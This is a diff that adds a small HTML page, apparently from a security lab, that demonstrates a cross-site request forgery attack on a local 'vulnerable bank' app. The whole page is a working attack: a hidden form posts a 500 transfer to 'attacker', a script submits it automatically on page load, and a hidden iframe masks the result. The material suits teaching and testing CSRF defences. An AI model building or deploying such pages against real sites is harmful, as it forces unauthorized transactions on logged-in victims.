@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Malicious</title>
+  <style>
+    body { font-family: Arial, sans-serif; margin: 20px; }
+    .box { padding: 10px; border: 1px solid #ccc; }
+  </style>
+</head>
+<body>
+  <h1>Malicious page</h1>
+  <div class="box">
+    <p>If victim is logged into vulnerable bank (port 5001), this auto-submits a transfer.</p>
+    <form id="attackForm" action="http://127.0.0.1:5001/transfer" method="POST" target="hiddenFrame">
+      <input type="hidden" name="recipient" value="attacker">
+      <input type="hidden" name="amount" value="500">
+    </form>
+    <iframe name="hiddenFrame" style="display:none;"></iframe>
+  </div>
+  <script>
+    window.onload = function() {
+      document.getElementById("attackForm").submit();
+    };
+  </script>
+</body>
+</html>
